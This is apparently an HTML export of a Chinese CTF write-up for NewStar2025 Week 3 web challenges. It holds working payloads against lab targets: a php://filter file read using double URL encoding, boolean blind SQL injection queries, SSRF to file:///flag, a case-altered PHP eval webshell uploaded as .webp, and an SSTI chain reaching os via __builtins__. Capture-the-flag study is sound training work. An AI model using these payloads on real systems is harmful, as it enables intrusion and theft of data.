@@ -1,0 +1,733 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>NewStar2025_Week3_Muelsyse_wen_问卷.md</title>
+<meta http-equiv="Content-type" content="text/html;charset=UTF-8">
+
+<style>
+/* https://github.com/microsoft/vscode/blob/master/extensions/markdown-language-features/media/markdown.css */
+/*---------------------------------------------------------------------------------------------
+ *  Copyright (c) Microsoft Corporation. All rights reserved.
+ *  Licensed under the MIT License. See License.txt in the project root for license information.
+ *--------------------------------------------------------------------------------------------*/
+
+body {
+	font-family: var(--vscode-markdown-font-family, -apple-system, BlinkMacSystemFont, "Segoe WPC", "Segoe UI", "Ubuntu", "Droid Sans", sans-serif);
+	font-size: var(--vscode-markdown-font-size, 14px);
+	padding: 0 26px;
+	line-height: var(--vscode-markdown-line-height, 22px);
+	word-wrap: break-word;
+}
+
+#code-csp-warning {
+	position: fixed;
+	top: 0;
+	right: 0;
+	color: white;
+	margin: 16px;
+	text-align: center;
+	font-size: 12px;
+	font-family: sans-serif;
+	background-color:#444444;
+	cursor: pointer;
+	padding: 6px;
+	box-shadow: 1px 1px 1px rgba(0,0,0,.25);
+}
+
+#code-csp-warning:hover {
+	text-decoration: none;
+	background-color:#007acc;
+	box-shadow: 2px 2px 2px rgba(0,0,0,.25);
+}
+
+body.scrollBeyondLastLine {
+	margin-bottom: calc(100vh - 22px);
+}
+
+body.showEditorSelection .code-line {
+	position: relative;
+}
+
+body.showEditorSelection .code-active-line:before,
+body.showEditorSelection .code-line:hover:before {
+	content: "";
+	display: block;
+	position: absolute;
+	top: 0;
+	left: -12px;
+	height: 100%;
+}
+
+body.showEditorSelection li.code-active-line:before,
+body.showEditorSelection li.code-line:hover:before {
+	left: -30px;
+}
+
+.vscode-light.showEditorSelection .code-active-line:before {
+	border-left: 3px solid rgba(0, 0, 0, 0.15);
+}
+
+.vscode-light.showEditorSelection .code-line:hover:before {
+	border-left: 3px solid rgba(0, 0, 0, 0.40);
+}
+
+.vscode-light.showEditorSelection .code-line .code-line:hover:before {
+	border-left: none;
+}
+
+.vscode-dark.showEditorSelection .code-active-line:before {
+	border-left: 3px solid rgba(255, 255, 255, 0.4);
+}
+
+.vscode-dark.showEditorSelection .code-line:hover:before {
+	border-left: 3px solid rgba(255, 255, 255, 0.60);
+}
+
+.vscode-dark.showEditorSelection .code-line .code-line:hover:before {
+	border-left: none;
+}
+
+.vscode-high-contrast.showEditorSelection .code-active-line:before {
+	border-left: 3px solid rgba(255, 160, 0, 0.7);
+}
+
+.vscode-high-contrast.showEditorSelection .code-line:hover:before {
+	border-left: 3px solid rgba(255, 160, 0, 1);
+}
+
+.vscode-high-contrast.showEditorSelection .code-line .code-line:hover:before {
+	border-left: none;
+}
+
+img {
+	max-width: 100%;
+	max-height: 100%;
+}
+
+a {
+	text-decoration: none;
+}
+
+a:hover {
+	text-decoration: underline;
+}
+
+a:focus,
+input:focus,
+select:focus,
+textarea:focus {
+	outline: 1px solid -webkit-focus-ring-color;
+	outline-offset: -1px;
+}
+
+hr {
+	border: 0;
+	height: 2px;
+	border-bottom: 2px solid;
+}
+
+h1 {
+	padding-bottom: 0.3em;
+	line-height: 1.2;
+	border-bottom-width: 1px;
+	border-bottom-style: solid;
+}
+
+h1, h2, h3 {
+	font-weight: normal;
+}
+
+table {
+	border-collapse: collapse;
+}
+
+table > thead > tr > th {
+	text-align: left;
+	border-bottom: 1px solid;
+}
+
+table > thead > tr > th,
+table > thead > tr > td,
+table > tbody > tr > th,
+table > tbody > tr > td {
+	padding: 5px 10px;
+}
+
+table > tbody > tr + tr > td {
+	border-top: 1px solid;
+}
+
+blockquote {
+	margin: 0 7px 0 5px;
+	padding: 0 16px 0 10px;
+	border-left-width: 5px;
+	border-left-style: solid;
+}
+
+code {
+	font-family: Menlo, Monaco, Consolas, "Droid Sans Mono", "Courier New", monospace, "Droid Sans Fallback";
+	font-size: 1em;
+	line-height: 1.357em;
+}
+
+body.wordWrap pre {
+	white-space: pre-wrap;
+}
+
+pre:not(.hljs),
+pre.hljs code > div {
+	padding: 16px;
+	border-radius: 3px;
+	overflow: auto;
+}
+
+pre code {
+	color: var(--vscode-editor-foreground);
+	tab-size: 4;
+}
+
+/** Theming */
+
+.vscode-light pre {
+	background-color: rgba(220, 220, 220, 0.4);
+}
+
+.vscode-dark pre {
+	background-color: rgba(10, 10, 10, 0.4);
+}
+
+.vscode-high-contrast pre {
+	background-color: rgb(0, 0, 0);
+}
+
+.vscode-high-contrast h1 {
+	border-color: rgb(0, 0, 0);
+}
+
+.vscode-light table > thead > tr > th {
+	border-color: rgba(0, 0, 0, 0.69);
+}
+
+.vscode-dark table > thead > tr > th {
+	border-color: rgba(255, 255, 255, 0.69);
+}
+
+.vscode-light h1,
+.vscode-light hr,
+.vscode-light table > tbody > tr + tr > td {
+	border-color: rgba(0, 0, 0, 0.18);
+}
+
+.vscode-dark h1,
+.vscode-dark hr,
+.vscode-dark table > tbody > tr + tr > td {
+	border-color: rgba(255, 255, 255, 0.18);
+}
+
+</style>
+
+<style>
+/* Tomorrow Theme */
+/* http://jmblog.github.com/color-themes-for-google-code-highlightjs */
+/* Original theme - https://github.com/chriskempson/tomorrow-theme */
+
+/* Tomorrow Comment */
+.hljs-comment,
+.hljs-quote {
+	color: #8e908c;
+}
+
+/* Tomorrow Red */
+.hljs-variable,
+.hljs-template-variable,
+.hljs-tag,
+.hljs-name,
+.hljs-selector-id,
+.hljs-selector-class,
+.hljs-regexp,
+.hljs-deletion {
+	color: #c82829;
+}
+
+/* Tomorrow Orange */
+.hljs-number,
+.hljs-built_in,
+.hljs-builtin-name,
+.hljs-literal,
+.hljs-type,
+.hljs-params,
+.hljs-meta,
+.hljs-link {
+	color: #f5871f;
+}
+
+/* Tomorrow Yellow */
+.hljs-attribute {
+	color: #eab700;
+}
+
+/* Tomorrow Green */
+.hljs-string,
+.hljs-symbol,
+.hljs-bullet,
+.hljs-addition {
+	color: #718c00;
+}
+
+/* Tomorrow Blue */
+.hljs-title,
+.hljs-section {
+	color: #4271ae;
+}
+
+/* Tomorrow Purple */
+.hljs-keyword,
+.hljs-selector-tag {
+	color: #8959a8;
+}
+
+.hljs {
+	display: block;
+	overflow-x: auto;
+	color: #4d4d4c;
+	padding: 0.5em;
+}
+
+.hljs-emphasis {
+	font-style: italic;
+}
+
+.hljs-strong {
+	font-weight: bold;
+}
+</style>
+
+<style>
+/*
+ * Markdown PDF CSS
+ */
+
+ body {
+	font-family: -apple-system, BlinkMacSystemFont, "Segoe WPC", "Segoe UI", "Ubuntu", "Droid Sans", sans-serif, "Meiryo";
+	padding: 0 12px;
+}
+
+pre {
+	background-color: #f8f8f8;
+	border: 1px solid #cccccc;
+	border-radius: 3px;
+	overflow-x: auto;
+	white-space: pre-wrap;
+	overflow-wrap: break-word;
+}
+
+pre:not(.hljs) {
+	padding: 23px;
+	line-height: 19px;
+}
+
+blockquote {
+	background: rgba(127, 127, 127, 0.1);
+	border-color: rgba(0, 122, 204, 0.5);
+}
+
+.emoji {
+	height: 1.4em;
+}
+
+code {
+	font-size: 14px;
+	line-height: 19px;
+}
+
+/* for inline code */
+:not(pre):not(.hljs) > code {
+	color: #C9AE75; /* Change the old color so it seems less like an error */
+	font-size: inherit;
+}
+
+/* Page Break : use <div class="page"/> to insert page break
+-------------------------------------------------------- */
+.page {
+	page-break-after: always;
+}
+
+</style>
+
+<script src="https://unpkg.com/mermaid/dist/mermaid.min.js"></script>
+</head>
+<body>
+  <script>
+    mermaid.initialize({
+      startOnLoad: true,
+      theme: document.body.classList.contains('vscode-dark') || document.body.classList.contains('vscode-high-contrast')
+          ? 'dark'
+          : 'default'
+    });
+  </script>
+<h1 id="week3-web-write-up">WEEK3 WEB WRITE UP</h1>
+<h2 id="ez-chain">ez-chain</h2>
+<p>访问https://靶机地址/</p>
+<pre><code>&lt;?php
+header('Content-Type: text/html; charset=utf-8');
+function filter($file) {
+    $waf = array('/',':','php','base64','data','zip','rar','filter','flag');
+    foreach ($waf as $waf_word) {
+        if (stripos($file, $waf_word) !== false) {
+            echo &quot;waf:&quot;.$waf_word;
+            return false;
+        }
+    }
+    return true;
+}
+
+function filter_output($data) {
+    $waf = array('f');
+    foreach ($waf as $waf_word) {
+        if (stripos($data, $waf_word) !== false) {
+            echo &quot;waf:&quot;.$waf_word;
+            return false;
+        }
+    }
+    while (true) {
+        $decoded = base64_decode($data, true);
+        if ($decoded === false || $decoded === $data) {
+            break;
+        }
+        $data = $decoded;
+    }
+    foreach ($waf as $waf_word) {
+        if (stripos($data, $waf_word) !== false) {
+            echo &quot;waf:&quot;.$waf_word;
+            return false;
+        }
+    }
+    return true;
+}
+
+if (isset($_GET['file'])) {
+    $file = $_GET['file'];
+    if (filter($file) !== true) {
+        die();
+    }
+    $file = urldecode($file);
+    $data = file_get_contents($file);
+    if (filter_output($data) !== true) {
+        die();
+    }
+    echo $data;
+}
+highlight_file(__FILE__);
+
+?&gt;
+</code></pre>
+<p>可知，我们需要传参<code>file</code>，file会经过filter的筛选，所以file中不能包含filter中的waf的词汇，也就是<code>'/',':','php','base64','data','zip','rar','filter','flag'</code></p>
+<p>然后我们对file参数进行url解码 <strong>(提示编码的方式)</strong> <span style="color: grey;"><em>因为地址栏会自动进行一次url解码，所以我们使用双重URL编码绕过</em></span> 然后读取解码后内容所指的文件，并将变量data赋值为文件中的字符串</p>
+<p>下一步，data会经过filter_outpot的筛选，所以data中不能包含字符<code>f</code>，但是<code>flag</code>中已经有<code>f</code>了，所以我们需要进行编码，已知大部分flag基本是由16进制数和下划线组成，那么只需要对flag进行ROT13编码就能保证不出现任何的<code>f</code></p>
+<p>接下来我们开始尝试常见的flag位置：首先/flag</p>
+<table>
+<thead>
+<tr>
+<th>file传参内容</th>
+<th>url编码</th>
+<th>双重url编码</th>
+<th>结果</th>
+<th>hyw</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>/flag</td>
+<td>%2f%66%6c%61%67</td>
+<td>%252f%2566%256c%2561%2567</td>
+<td>waf:f</td>
+<td>说明flag确实在\flag中</td>
+</tr>
+<tr>
+<td>php://filter/string.rot13/resource=/flag</td>
+<td>%70%68%70%3a%2f%2f%66%69%6c%74%65%72%2f%73%74%72%69%6e%67%2e<br>%72%6f%74%31%33%2f%72%65%73%6f%75%72%63%65%3d%2f%66%6c%61%67</td>
+<td>%2570%2568%2570%253a%252f%252f%2566%2569%256c%2574%2565%2572<br>%252f%2573%2574%2572%2569%256e%2567%252e%2572%256f%2574%2531<br>%2533%252f%2572%2565%2573%256f%2575%2572%2563%2565%253d%252f<br>%2566%256c%2561%2567</td>
+<td>synt{flag内容的ROT13编码}</td>
+<td>找到flag</td>
+</tr>
+</tbody>
+</table>
+<p>接下来对synt{flag内容的ROT13编码}进行ROT13解码，得到flag{flag内容}</p>
+<p>尝试提交，成功</p>
+<hr>
+<h2 id="%E7%99%BD%E5%B8%BD%E5%B0%8Fk%E7%9A%84%E6%95%85%E4%BA%8B2">白帽小K的故事（2）</h2>
+<p>访问https://靶机地址/</p>
+<ol>
+<li>过剧情，可知flag在数据库中，点击按钮进入跳转http://靶机地址/panel/</li>
+<li>发现默认查询amiya，点击EXECUTE QUERY，返回：找到了！干员: amiya</li>
+<li>进入提示http://靶机地址/hint/ 可知查询语句为<code>SELECT 1 from Terra.animal WHERE name = '$name'</code>，语句的意思是在Terra数据库中的animal表的name列里查询数据为$name的数据，并且提示盲注，猜测该题可能是布尔盲注，需要猜flag<span style="color: grey;"><em>（此处提示有误（？），测出来没有animal表，只有animals表）</em></span></li>
+<li>回到终端界面，先尝试确定waf，输入<code>'OR'1'='1</code>返回：<strong>找到了</strong>(真)；输入<code>'OR'1 '='1 </code>返回：<strong>并没有这种干员</strong>(假)；说明空格&quot;<code> </code>&quot;被过滤了，尝试用()替代空格，即<code>'OR'1()'='1()</code>返回：找到了.决定用()代替空格</li>
+<li>接下来测试数据库<code>'OR(database()=database())OR'1'=2</code>返回：<strong>找到了</strong>；说明数据库应该是MySQL</li>
+<li>然后我们查看animals表中有无flag<span style="color: grey;"><em>(下文的查询语句省略 ‘OR(*)OR'1'='1，*为查询语句)</em> </span>
+<ol>
+<li>首先测试name列<code>EXISTS(SELECT(1)FROM(Terra.animals)WHERE(name)LIKE('flag%'))</code>返回：<strong>并没有这种干员</strong>；</li>
+<li>下一步寻找是否存在列
+<ul>
+<li>我们知道，MySQL的系统数据库为<code>information_schema</code>，数据库里有四个表<code>schemata</code>(数据库信息)、<code>tables</code>(表信息)、<code>columns</code>(列信息)、<code>statistics</code> 表(索引信息)</li>
+<li>测试Terra.animals中有多少列
+<code>(SELECT(COUNT(*))FROM(information_schema.columns)WHERE(TABLE_SCHEMA='Terra')AND(TABLE_NAME='animals'))=1</code>
+逐渐增大最后的数字，确定animals表一共4列</li>
+<li>测试常见列名<strong>id</strong>，可知第一列：
+<code>'EXISTS(SELECT(1)FROM(information_schema.columns)WHERE(TABLE_SCHEMA='Terra'AND(TABLE_NAME='animals')AND(ORDINAL_POSITION=1)AND(COLUMN_NAME='id')))</code>
+返回：<strong>找到了</strong></li>
+<li>测试已知列名<strong>name</strong>，可知第二列：
+<code>'EXISTS(SELECT(1)FROM(information_schema.columns)WHERE(TABLE_SCHEMA='Terra'AND(TABLE_NAME='animals')AND(ORDINAL_POSITION=2)AND(COLUMN_NAME='name')))</code>
+返回：<strong>找到了</strong></li>
+<li>寻找剩余两列
+<code>EXISTS(SELECT(1)FROM(information_schema.columns)WHERE(TABLE_SCHEMA='Terra'AND(TABLE_NAME='animals')AND(ORDINAL_POSITION=3)AND(SUBSTRING(COLUMN_NAME,1,1)='a')))</code>
+通过调整ORDINAL_POSITION和SUBSTRING的参数，可以找到第三列为<strong>species</strong>；第四列为<strong>age</strong></li>
+</ul>
+</li>
+<li>在剩余的列中查找flag
+<code>EXISTS(SELECT(1)FROM(Terra.animals)WHERE(id)LIKE('flag%'))</code>更改查询条件的列名，发现均返回：<strong>并没有这种干员</strong>；说明flag不在animals表中</li>
+</ol>
+</li>
+<li>下一步寻找flag是否在数据库Terra中，先查找Terra数据库中是否有其他表
+<code>(SELECT(COUNT(*))FROM(information_schema.tables)WHERE(TABLE_SCHEMA='Terra'))=1</code>返回：<strong>找到了</strong>；说明只有animals一个表</li>
+<li>再者寻找别的数据库，<code>(SELECT(COUNT(*))FROM(information_schema.schemata))=1</code>，逐渐增大最后数字，确定一共有6个数据库。已知MySQL一般会建立4个默认的数据库，分别是<code>information_schema</code>、<code>sys</code>、<code>performance_schema</code>、<code>mysql</code>;然后用<code>EXISTS(SELECT(1)FROM(information_schema.schemata)WHERE(SCHEMA_NAME='sys'))</code>分别确定这4个数据库存在</li>
+<li>现在我们找到了5个数据库，开始排查第6个数据库的名字，因为数据库按字母顺序排列
+<code>(SELECT(COUNT(*))FROM(information_schema.schemata)WHERE(SCHEMA_NAME&lt;'Terra'))=0</code>返回：并没有这种干员；说明，第6个数据库的首字母大写，且在T之前；查询
+<code>EXISTS(SELECT(1)FROM(information_schema.schemata)WHERE(SUBSTRING(SCHEMA_NAME,1,1)='A'))</code>通过调整SUNSTRING的参数，可以找到数据库名为<strong>Flag</strong></li>
+<li>同步骤7确定数据库有1个表，再同步骤6-2确定表名为flag，表只有一列，列名为flag</li>
+<li>使用如下语句，已知flag由16进制数+下划线<code>_</code>+花括号<code>{}</code>组成，提取flag
+<code>EXISTS(SELECT(1)FROM(Flag.flag)WHERE(flag)LIKE'flag{%')</code></li>
+<li>提交验证，成功</li>
+</ol>
+<hr>
+<h2 id="mygo">mygo!!!</h2>
+<p>访问https://靶机地址/</p>
+<p>来到一个音乐播放器界面</p>
+<p>提供了4首歌</p>
+<ul>
+<li>春日影</li>
+<li>诗超绊</li>
+<li>迷星叫</li>
+<li>flag</li>
+</ul>
+<p>查看html响应可知flag地址处标着<a href="http://localhost/???">http://localhost/???</a>，说明我们应该查找flag的地址</p>
+<p>使用dirsearch工具寻找当前目录下的文件，在bash输入<code>dirsearch -u http://靶机地址/ -e *,php,txt,mp3</code></p>
+<p>可以查询到存在<strong>flag.php</strong></p>
+<pre><code>你是外地人，我只要&quot;本地&quot;人
+</code></pre>
+<p>显然结合之前的内容，此处本地应该指的是http://localhost/ 或 127.0.0.1</p>
+<p>回到index.php，我们可以看到&lt;script&gt;标签中</p>
+<pre><code>&lt;script&gt;
+    const player = document.getElementById('player');
+    document.querySelectorAll('.ghost-btn').forEach(btn =&gt; {
+    btn.addEventListener('click', () =&gt; {
+        const url = btn.getAttribute('data-url');
+        // 通过 PHP 代理播放
+        player.src = `index.php?proxy=${encodeURIComponent(url)}`;
+        player.play();
+    });
+    });
+&lt;/script&gt;
+</code></pre>
+<p>调用音乐文件是通过index.php?proxy={}来调用的，所以我们访问https://靶机地址/index.php?proxy=http://localhost/flag.php 进入到flag.php的界面</p>
+<pre><code>&lt;?php
+$client_ip = $_SERVER['REMOTE_ADDR'];
+
+// 只允许本地访问
+if ($client_ip !== '127.0.0.1' &amp;&amp; $client_ip !== '::1') {
+    header('HTTP/1.1 403 Forbidden');
+    echo &quot;你是外地人，我只要\&quot;本地\&quot;人&quot;;
+    exit;
+}
+
+highlight_file(__FILE__);
+if (isset($_GET['soyorin'])) {
+    $url = $_GET['soyorin'];
+
+    echo &quot;flag在根目录&quot;;
+    // 普通请求
+    $ch = curl_init($url);
+    curl_setopt($ch, CURLOPT_RETURNTRANSFER, false); // 直接输出给浏览器
+    curl_setopt($ch, CURLOPT_FOLLOWLOCATION, true);
+    curl_setopt($ch, CURLOPT_BUFFERSIZE, 8192);
+    curl_exec($ch);
+    curl_close($ch);
+    exit;
+}
+
+?&gt;
+</code></pre>
+<p>阅读代码可知，我们要传一个名为soyorin的参数，直接输出soyorin传入的URL的内容到浏览器，并且flag在根目录。传入soyorin=file:///flag，界面即显示flag，尝试提交，成功</p>
+<hr>
+<h2 id="%E5%B0%8Fe%E7%9A%84%E7%A7%98%E5%AF%86%E8%AE%A1%E5%88%92">小E的秘密计划</h2>
+<pre><code>无论是临时的备份，还是版本管理上的小疏忽，甚至是Mac系统自动生成的文件，都可能成为你解开“Project X”秘密的关键......
+</code></pre>
+<p>访问https://靶机地址/ 发现</p>
+<blockquote>
+<p>tips：先找到网站备份文件</p>
+</blockquote>
+<p>使用dirsearch工具寻找当前目录下的文件，在bash输入<code>dirsearch -u http://靶机地址/ -e *,zip,rar,7z,bak</code>，发现/css和/www.zip可访问，直接访问http://靶机地址/www.zip 下载压缩包，找到备份文件</p>
+<p>解压后进入，发现有文件夹/css；文件夹/public-555edc76-9621-4997-86b9-01483a50293e；文件index.html，这联系上面dirsearch查到了/css，提示我们可以访问https://靶机地址/public-555edc76-9621-4997-86b9-01483a50293e 可以看到一个登录界面，以及提示</p>
+<blockquote>
+<p>tips: 默认密码使用uuid4生成，不可能被爆破</p>
+</blockquote>
+<p>利用bash进入public-555edc76-9621-4997-86b9-01483a50293e文件夹，发现版本管理工具git的文件夹，在文件夹中利用bash执行<code>git log</code>展示版本历史记录，发现有<strong>1389b47初始化</strong>，<strong>5f8ecc0新增提示</strong>，<strong>5fef682(HEAD -&gt; master)删除提示</strong>三个记录</p>
+<p>分析各个记录</p>
+<ol>
+<li><code>git show 1389b47</code>
+<ul>
+<li>发现了login.php的源代码</li>
+<li>发现了index.html的源代码</li>
+<li>发现login.php引用了一个user.php，但是user.php不存在</li>
+</ul>
+</li>
+<li><code>git show 5f8ecc0</code>
+<ul>
+<li>发现tips.txt</li>
+<li>
+<blockquote>
+<p>tips：什么是branch</p>
+</blockquote>
+</li>
+</ul>
+</li>
+<li><code>git show 5fef682</code>同上</li>
+</ol>
+<p>显然user.php从未被添加但是被引用，很可疑，联系提示branch(分支)，那么我们开始查找分支，<code>git branch</code>，发现只有master这一个分支，但是master分支只有删除提示，联想到可能有分支被删除了，我们查看日志<code>git reflog</code></p>
+<blockquote>
+<p>5fef682 (HEAD -&gt; master) HEAD@{0}: commit: 删除提示
+5f8ecc0 HEAD@{1}: commit: 新增提示
+1389b47 HEAD@{2}: checkout: moving from test to master
+353b98f HEAD@{3}: commit: 测试，这个branch会删
+1389b47 HEAD@{4}: checkout: moving from master to test
+1389b47 HEAD@{5}: commit (initial): 初始化</p>
+</blockquote>
+<p>可见还有一个test分支但是被删除,我们重塑这个分支<code>git branch test 353b98f</code>，然后回复原本的提交<code>git checkout test</code>，接着显示提交的内容<code>git show</code>，返回</p>
+<pre><code>&lt;?php
+
+function getUserData() {
+    return [
+        'username' =&gt; 'admin',
+        'password' =&gt; 'f75cc3eb-21e0-4713-9c30-998a8edb13de'
+    ];
+}
+</code></pre>
+<p>现在我们获得账密了，前往提交，自动跳转http://靶机地址/secret-1c84a90c-d114-4acd-b799-1bc5a2b7be50/
+界面显示：</p>
+<blockquote>
+<p>恭喜你，离flag只差一步了。提示：小E拿mac写的这段代码。这会泄露什么吗？</p>
+</blockquote>
+<p>想到题目中的提示：Mac系统自动生成的文件，可知需要.DS_Store文件(也可以通过dirsearch查找到文件)，访问http://靶机地址/secret-1c84a90c-d114-4acd-b799-1bc5a2b7be50/.DS_Store 可以下载到.DS_Store文件，接下来打开运行macOS的电脑，导入.DS_Store文件，运行<code>file .DS_Store</code>或者使用python程序</p>
+<pre><code>from ds_store import DSStore
+
+with DSStore.open('.DS_Store', 'r') as store:
+    for entry in store:
+        if hasattr(entry, 'filename'):
+            print(f&quot;{entry.filename}&quot;)
+</code></pre>
+<p>查看/运行结果：ffffllllaaaagggg114514；这显然不是flag，想半天没招了，尝试访问http://靶机地址/secret-1c84a90c-d114-4acd-b799-1bc5a2b7be50/ffffllllaaaagggg114514 ，最终显示flag{flag内容}</p>
+<p>尝试提交，成功。</p>
+<hr>
+<h2 id="mirrorgate">mirror_gate</h2>
+<pre><code>小M是一名安全爱好者，他为自己搭建了一个个人文件上传服务。他声称：“我的服务器只允许上传合法且安全的文件，其他任何类型的文件都会被无情地拒绝！”
+
+然而，真的是这样吗？请设法找出他系统中的应用配置缺陷，突破上传限制。
+</code></pre>
+<p>访问https://靶机地址/</p>
+<p>根据提示，我们应该找出应用设置缺陷</p>
+<p>随意上传一个普通的txt文件，找到其上传到的地址为https://靶机地址/uploads/时间_文件名.txt ；那么直接访问https://靶机地址/uploads/ 显示<img src="Apache.png" alt="Apache"></p>
+<p>可知网页建立在Apache服务器上，又知道.htaccess是Apache Web服务器的配置文件，我们访问https://靶机地址/uploads/.htaccess 可以看到以下内容</p>
+<blockquote>
+<p>AddType application/x-httpd-php .webp</p>
+</blockquote>
+<p>意思是将.webp图片当成php文件来执行</p>
+<p>那么我们上传一个.webp文件，内容是&lt;?php @eval($_POST[&quot;cmd&quot;]);</p>
+<p>发现被拦截，接下来尝试绕过，首先尝试大小写绕过，将内容改为&lt;?PHP @EVAL($_POST[&quot;cmd&quot;]);，成功上传</p>
+<p>接下来打开文件所在网页，使用蚁剑托管，可以在网站根目录中找到flag.php和icq_flag.txt文件
+<img src="antsword.png" alt="antsword">
+任意一个双击打开均可获得flag，尝试提交，成功</p>
+<hr>
+<h2 id="whossti">who'ssti</h2>
+<p>下载附件并访问https://靶机地址/</p>
+<p>阅读题目名称猜测是SSTI漏洞</p>
+<p>阅读附件app.py可知我们需要调用func_List中随机抽出的5个need_list函数名所指的函数</p>
+<p>因为给了附件app.py我们可以本地运行flask来进行调试，并可以查看控制台输出</p>
+<p>将<code>#print(func_name)</code>中注释符删除，开始调试</p>
+<p>运行<code>flask run</code></p>
+<p>输入{{7*7}},控制台输出调用的函数与数字<code>49</code>确定ssti漏洞存在</p>
+<p>接下来构建SSTI利用链获取 <strong>builtins</strong> 访问权限</p>
+<pre><code>{% set b = ''.__class__.__mro__[1].__subclasses__()[N].__init__.__globals__['__builtins__'] %}
+</code></pre>
+<p>N的数值需要测试</p>
+<p>然后针对不同的需求，找到python不同模块中的函数</p>
+<table>
+<thead>
+<tr>
+<th>函数名</th>
+<th>模块</th>
+<th>payload</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>get_close_matches</td>
+<td>difflib</td>
+<td>{{ b.__import__('difflib').get_close_matches('a',['a']) }}</td>
+</tr>
+<tr>
+<td>dedent</td>
+<td>textwrap</td>
+<td>{{ b.__import__('textwrap').dedent(' a') }}</td>
+</tr>
+<tr>
+<td>fmean</td>
+<td>statistics</td>
+<td>{{ b.__import__('statistics').fmean([1,2,3]) }}</td>
+</tr>
+<tr>
+<td>listdir</td>
+<td>os</td>
+<td>{{ b.__import__('os').listdir('.') }}</td>
+</tr>
+<tr>
+<td>search</td>
+<td>re</td>
+<td>{{ b.__import__('re').search('a','a')}}</td>
+</tr>
+<tr>
+<td>randint</td>
+<td>random</td>
+<td>{{ b.__import__('random').randint(1, 10) }}</td>
+</tr>
+<tr>
+<td>load</td>
+<td>numpy</td>
+<td>{{ b.__import__('numpy').load }}</td>
+</tr>
+<tr>
+<td>sum</td>
+<td>numpy</td>
+<td>{{ b.__import__('numpy').sum([1,2,3]) }}</td>
+</tr>
+<tr>
+<td>findall</td>
+<td>re</td>
+<td>{{ b.__import__('re').search('a','a') }}</td>
+</tr>
+<tr>
+<td>mean</td>
+<td>numpy</td>
+<td>{{ b.__import__('numpy').mean([1, 2, 3, 4, 5]) }}</td>
+</tr>
+<tr>
+<td>choice</td>
+<td>random</td>
+<td>{{ b.__import__('random').choice(['a']) }}</td>
+</tr>
+</tbody>
+</table>
+<p>多次测试可得，N取202、250等值时均可成功调用</p>
+<p>调用全部的输出后，返回 json：{&quot;flag&quot;:&quot;flag{flag值}&quot;}</p>
+<p>尝试提交，成功</p>
+
+</body>
+</html>
